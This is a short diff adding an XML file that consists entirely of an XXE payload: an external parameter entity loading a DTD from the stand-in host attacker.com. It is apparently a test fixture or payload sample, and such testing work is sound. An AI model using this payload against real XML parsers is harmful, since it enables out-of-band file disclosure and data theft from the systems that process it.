@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE root [
+<!ENTITY % remote SYSTEM "http://attacker.com/evil.dtd">
+%remote;
+]>
+<root></root>
